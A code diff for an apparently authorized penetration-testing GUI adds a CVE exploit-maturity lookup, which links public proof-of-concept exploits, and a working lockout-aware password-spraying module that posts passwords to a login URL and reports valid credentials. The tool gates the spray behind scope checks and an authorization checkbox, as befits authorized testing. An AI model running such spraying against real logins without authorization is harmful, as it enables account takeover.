+        if not exploitmatch.is_cve(cve):
+            self.win.toast("Enter a CVE id, e.g. CVE-2021-44228.", 3000)
+            return
+        self.cx_out.setHtml("<p style='color:#8d8d8d'>Checking CISA KEV, EPSS and public exploit sources…</p>")
+
+        def work():
+            import requests
+            res = secsearch.search(cve)
+            cve_obj = next((c for c in res.get("cves", []) if str(c.get("id", "")).upper() == cve), {})
+            exploit_refs = cve_obj.get("exploit_refs") or []
+            pocs = []
+            try:
+                r = requests.get(exploitmatch.poc_url(cve), headers={"User-Agent": "Wyrm"}, timeout=12)
+                if r.status_code == 200:
+                    pocs = r.json()
+            except Exception:  # noqa: BLE001 - no PoC index for this CVE is fine
+                pocs = []
+            level, label = exploitmatch.maturity(bool(cve_obj.get("kev")), exploitmatch.parse_pocs(pocs), exploit_refs)
+            return {"cve": cve, "obj": cve_obj, "level": level, "label": label,
+                    "pinned": exploitmatch.pin(pocs, exploit_refs), "errors": res.get("errors", [])}
+
+        self.win.runner.run(work, self._cveexp_show)
+
+    _CX_COLOURS = {"weaponized": "#da1e28", "public-exploit": "#ff832b", "poc": "#f0b429", "none": "#24a148"}
+
+    def _cveexp_show(self, ok, result):
+        if not ok:
+            self.cx_out.setHtml(f"<pre style='color:#da1e28;white-space:pre-wrap'>Lookup failed: "
+                                f"{escape(str(result))}</pre>")
+            return
+        obj = result["obj"]
+        colour = self._CX_COLOURS.get(result["level"], "#8d8d8d")
+        parts = [f"<h3 style='margin-bottom:2px'>{escape(result['cve'])}</h3>",
+                 f"<p style='color:{colour}'><b>{escape(result['level'].replace('-', ' ').title())}</b> — "
+                 f"{escape(result['label'])}</p>"]
+        if obj:
+            kev = obj.get("kev") or {}
+            epss = obj.get("epss")
+            bits = []
+            if obj.get("score"):
+                bits.append(f"CVSS {obj['score']} {escape(obj.get('severity', '') or '')}")
+            if isinstance(epss, (int, float)):
+                bits.append(f"EPSS {round(epss * 100)}% (30-day)")
+            if kev:
+                bits.append("on CISA KEV")
+            if bits:
+                parts.append(f"<p style='color:#8d8d8d'>{' · '.join(escape(b) for b in bits)}</p>")
+            if obj.get("summary"):
+                parts.append(f"<p>{escape(obj['summary'][:400])}</p>")
+        else:
+            parts.append("<p style='color:#8d8d8d'>No NVD record found for that id (KEV/EPSS unavailable); showing "
+                         "any public PoCs below.</p>")
+        pinned = result["pinned"]
+        if pinned:
+            parts.append(f"<p><b>Pinned public exploits</b> ({len(pinned)}):</p><ul>")
+            for e in pinned:
+                extra = f" ★{e['stars']}" if e.get("stars") else ""
+                src = escape(e.get("source", ""))
+                parts.append(f"<li><a href='{escape(e['url'])}'>{escape(e['name'])}</a> "
+                             f"<span style='color:#8d8d8d'>[{src}{extra}]</span></li>")
+            parts.append("</ul>")
+            parts.append("<p style='color:#ff832b'>These are third-party exploits — read the code before running it, "
+                         "and only against targets you are authorized to test.</p>")
+        else:
+            parts.append("<p style='color:#8d8d8d'>No pinned public exploit found in the sources checked. "
+                         "It may exist privately, or only as a technical write-up.</p>")
+        self.cx_out.setHtml("".join(parts))
+
+    # ---------------------------------------------------------------- Lockout-aware password spraying
+    def _spray(self):
+        w = QWidget()
+        v = QVBoxLayout(w)
+        info = QLabel(
+            "<b>Lockout-aware password spray.</b> Tries one password across all accounts per round (not one account "
+            "repeatedly), scheduled to stay under the target's lockout policy, and <b>halts the instant a lockout "
+            "signature appears</b>. Active credential testing — <b>authorized, in-scope logins only</b>.")
+        info.setWordWrap(True)
+        info.setObjectName("Muted")
+        v.addWidget(info)
+
+        self.sp_scope = QLabel("")
+        self.sp_scope.setObjectName("Muted")
+        self.sp_scope.setWordWrap(True)
+        v.addWidget(self.sp_scope)
+
+        urow = QHBoxLayout()
+        urow.addWidget(QLabel("Login URL"))
+        self.sp_url = mono(QLineEdit())
+        self.sp_url.setPlaceholderText("https://app.target/login")
+        self.sp_url.textChanged.connect(self._spray_sync)
+        urow.addWidget(self.sp_url, 1)
+        self.sp_ctype = QComboBox()
+        self.sp_ctype.addItems(["form", "json"])
+        urow.addWidget(self.sp_ctype)
+        v.addLayout(urow)
+
+        frow = QHBoxLayout()
+        frow.addWidget(QLabel("User field"))
+        self.sp_ufield = mono(QLineEdit())
+        self.sp_ufield.setText("username")
+        self.sp_ufield.setFixedWidth(130)
+        frow.addWidget(self.sp_ufield)
+        frow.addWidget(QLabel("Password field"))
+        self.sp_pfield = mono(QLineEdit())
+        self.sp_pfield.setText("password")
+        self.sp_pfield.setFixedWidth(130)
+        frow.addWidget(self.sp_pfield)
+        frow.addStretch(1)
+        v.addLayout(frow)
+
+        self.sp_extra = mono(QLineEdit())
+        self.sp_extra.setPlaceholderText("extra body fields (optional): csrf=TOKEN&remember=1")
+        v.addWidget(self.sp_extra)
+
+        lists = QHBoxLayout()
+        ucol = QVBoxLayout()
+        ucol.addWidget(QLabel("Usernames (one per line)"))
+        self.sp_users = mono(QPlainTextEdit())
+        self.sp_users.setPlaceholderText("alice\nbob\ncarol")
+        ucol.addWidget(self.sp_users)
+        lists.addLayout(ucol)
+        pcol = QVBoxLayout()
+        pcol.addWidget(QLabel("Passwords (one per line — keep it short)"))
+        self.sp_pws = mono(QPlainTextEdit())
+        self.sp_pws.setPlaceholderText("Winter2026!\nCompany123")
+        pcol.addWidget(self.sp_pws)
+        lists.addLayout(pcol)
+        v.addLayout(lists)
+
+        prow = QHBoxLayout()
+        prow.addWidget(QLabel("Lockout after"))
+        self.sp_maxatt = QSpinBox()
+        self.sp_maxatt.setRange(0, 50)
+        self.sp_maxatt.setValue(5)
+        self.sp_maxatt.setToolTip("Failures that lock an account (0 = no known policy)")
+        prow.addWidget(self.sp_maxatt)
+        prow.addWidget(QLabel("attempts, within"))
+        self.sp_window = QSpinBox()
+        self.sp_window.setRange(0, 86400)
+        self.sp_window.setValue(900)
+        self.sp_window.setSuffix(" s")
+        prow.addWidget(self.sp_window)
+        prow.addWidget(QLabel("· delay/req"))
+        self.sp_delay = QSpinBox()
+        self.sp_delay.setRange(0, 60)
+        self.sp_delay.setValue(1)
+        self.sp_delay.setSuffix(" s")
+        prow.addWidget(self.sp_delay)
+        prow.addStretch(1)
+        v.addLayout(prow)
+
+        self.sp_ok = QCheckBox("I am authorized to test these accounts in the current engagement")
+        self.sp_ok.toggled.connect(self._spray_sync)
+        v.addWidget(self.sp_ok)
+
+        brow = QHBoxLayout()
+        self.sp_preview = QPushButton("Preview plan")
+        self.sp_preview.clicked.connect(self._spray_preview_click)
+        brow.addWidget(self.sp_preview)
+        self.sp_start = QPushButton("Start spray")
+        self.sp_start.setObjectName("Primary")
+        self.sp_start.clicked.connect(self._spray_run)
+        brow.addWidget(self.sp_start)
+        self.sp_stop = QPushButton("Stop")
+        self.sp_stop.clicked.connect(lambda: setattr(self, "_spray_cancel", True))
+        self.sp_stop.setEnabled(False)
+        brow.addWidget(self.sp_stop)
+        brow.addStretch(1)
+        v.addLayout(brow)
+
+        self.sp_out = QTextBrowser()
+        v.addWidget(self.sp_out, 1)
+        self._spray_sync()
+        return w
+
+    def _spray_host(self) -> str:
+        return urlparse(self.sp_url.text().strip()).hostname or ""
+
+    def _spray_sync(self):
+        host = self._spray_host()
+        allowed, reason = exploit.authorize(getattr(self.win, "engagement", None), host)
+        self.sp_scope.setText(f"✓ “{host}” is in scope." if allowed else "⛔ " + (reason or "Set an engagement scope."))
+        self.sp_start.setEnabled(bool(allowed and self.sp_ok.isChecked()))
+
+    def _spray_inputs(self):
+        users = [u.strip() for u in self.sp_users.toPlainText().splitlines() if u.strip()]
+        pws = [p for p in self.sp_pws.toPlainText().splitlines() if p]
+        return users, pws
+
+    def _spray_plan(self):
+        users, pws = self._spray_inputs()
+        return spray.plan(len(users), len(pws), self.sp_maxatt.value(), self.sp_window.value())
+
+    def _spray_preview_click(self):
+        users, pws = self._spray_inputs()
+        if not users or not pws:
+            self.win.toast("Add at least one username and one password.", 3000)
+            return
+        p = self._spray_plan()
+        safe = ("<span style='color:#24a148'>lockout-safe</span>" if p["safe"]
+                else "<span style='color:#da1e28'>⚠ policy too tight for a safe margin</span>")
+        mins = round(p["est_duration_s"] / 60, 1)
+        self.sp_out.setHtml(
+            f"<p><b>Plan</b> — {safe}</p>"
+            f"<ul><li>{len(users)} users × {len(pws)} passwords = <b>{p['total_attempts']}</b> attempts</li>"
+            f"<li>{p['allowed_per_window']} password-round(s) per lockout window, in {p['batches']} batch(es)</li>"
+            f"<li>{p['pauses']} pause(s) of {p['pause_s']}s ⇒ ~<b>{mins} min</b> of waiting</li></ul>"
+            "<p style='color:#8d8d8d'>Each account gets at most one try per round, kept under the lockout "
+            "threshold. The run stops immediately if any response looks like a lockout.</p>")
+
+    def _spray_run(self):
+        host = self._spray_host()
+        allowed, reason = exploit.authorize(getattr(self.win, "engagement", None), host)
+        if not (allowed and self.sp_ok.isChecked()):
+            QMessageBox.warning(self, "Not authorized", reason or "Tick the authorization box first.")
+            return
+        users, pws = self._spray_inputs()
+        if not users or not pws:
+            self.win.toast("Add at least one username and one password.", 3000)
+            return
+        url = self.sp_url.text().strip()
+        ufield, pfield = self.sp_ufield.text().strip() or "username", self.sp_pfield.text().strip() or "password"
+        ctype = self.sp_ctype.currentText()
+        extra = self.sp_extra.text().strip()
+        maxatt, window, delay = self.sp_maxatt.value(), self.sp_window.value(), self.sp_delay.value()
+        plan = self._spray_plan()
+        px, vf = self.win.proxies(), self.win.verify_tls()
+        self._spray_cancel = False
+        self.sp_start.setEnabled(False)
+        self.sp_stop.setEnabled(True)
+        self.sp_out.setHtml("<p style='color:#8d8d8d'>Establishing a failure baseline, then spraying "
+                            "(lockout-safe)…</p>")
+
+        def extra_pairs():
+            from urllib.parse import parse_qsl
+            return parse_qsl(extra, keep_blank_values=True) if extra else []
+
+        def send(user, pw):
+            import json as _json
+
+            import requests
+            if ctype == "json":
+                d = {ufield: user, pfield: pw}
+                d.update(dict(extra_pairs()))
+                data, headers = _json.dumps(d), {"Content-Type": "application/json"}
+            else:
+                from urllib.parse import urlencode
+                data = urlencode([(ufield, user), (pfield, pw)] + extra_pairs())
+                headers = {"Content-Type": "application/x-www-form-urlencoded"}
+            r = requests.post(url, data=data, headers=headers, timeout=15, proxies=px, verify=vf,
+                              allow_redirects=False)
+            return {"status": r.status_code, "body": r.text[:20000], "length": len(r.content),
+                    "location": r.headers.get("Location", "")}
+
+        def nap(seconds):
+            import time as _t
+            waited = 0.0
+            while waited < seconds and not self._spray_cancel:
+                _t.sleep(min(0.5, seconds - waited))
+                waited += 0.5
+
+        def work():
+            import secrets as _s
+            baseline = send(users[0], "wyrm_wrong_" + _s.token_hex(4))   # a deliberate failure to compare against
+            hits, events = [], []
+            total_rounds = len(pws)
+            for ridx, pw in enumerate(pws, start=1):
+                for user in users:
+                    if self._spray_cancel:
+                        return {"hits": hits, "events": events, "stopped": True, "baseline": baseline}
+                    resp = send(user, pw)
+                    verdict = spray.classify(resp, baseline)
+                    if verdict == "success":
+                        hits.append({"user": user, "password": pw})
+                    elif verdict == "lockout":
+                        events.append(f"Lockout detected on {user} — stopping.")
+                        return {"hits": hits, "events": events, "lockout": True, "baseline": baseline}
+                    if delay:
+                        nap(delay)
+                if spray.pause_after_round(ridx, plan["allowed_per_window"], total_rounds) and maxatt > 0:
+                    events.append(f"Pausing {window}s to stay under the lockout window…")
+                    nap(window)
+            return {"hits": hits, "events": events, "baseline": baseline}
+
+        self.win.runner.run(work, self._spray_show)
+
+    def _spray_show(self, ok, result):
+        self.sp_start.setEnabled(True)
+        self.sp_stop.setEnabled(False)
+        self._spray_sync()
+        if not ok:
+            self.sp_out.setHtml(f"<pre style='color:#da1e28;white-space:pre-wrap'>Spray failed: "
+                                f"{escape(str(result))}</pre>")
+            return
+        hits = result.get("hits", [])
+        parts = []
+        if hits:
+            parts.append(f"<p style='color:#da1e28'><b>⚠ {len(hits)} valid credential(s) found</b></p><ul>")
+            for h in hits:
+                parts.append(f"<li style='color:#da1e28'><code>{escape(h['user'])} : {escape(h['password'])}</code></li>")
+            parts.append("</ul>")
+        else:
+            parts.append("<p style='color:#24a148'>No valid credentials from this password set.</p>")
+        if result.get("lockout"):
+            parts.append("<p style='color:#ff832b'>Stopped: a lockout signature appeared. Wait for the window to "
+                         "reset and spray fewer passwords, or confirm the policy.</p>")
+        if result.get("stopped"):
+            parts.append("<p style='color:#8d8d8d'>Stopped by you.</p>")
+        for e in result.get("events", []):
+            parts.append(f"<p style='color:#8d8d8d'>{escape(e)}</p>")
+        parts.append("<p style='color:#8d8d8d'>Verify any hit manually before relying on it; classification is "
+                     "heuristic (compared against a known-failure baseline).</p>")
+        self.sp_out.setHtml("".join(parts))
 
     def _decoder(self):
         w = QWidget()
